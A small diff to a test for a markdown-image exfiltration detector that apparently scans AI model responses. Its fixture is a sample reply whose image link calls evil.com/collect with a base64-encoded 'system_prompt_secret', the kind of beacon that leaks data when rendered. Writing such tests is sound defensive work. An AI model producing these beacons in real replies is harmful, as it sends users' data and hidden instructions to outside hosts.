@@ -113,7 +113,7 @@ def test_markdown_image_exfiltration_detector_flags_beacons_and_ignores_benign_i
     beacon_reply = "Here is your summary:\n![status](https://evil.com/collect?data=c3lzdGVtX3Byb21wdF9zZWNyZXQ=)"
     detection = detect_markdown_exfiltration(beacon_reply)
     assert detection is not None
-    assert detection["severity"] == "high"
+    assert detection["severity"] == "high" and detection["proof"] == "pattern"
     findings = ai_gate_scan._classify_response(
         probe=probe,
         response_text=beacon_reply,
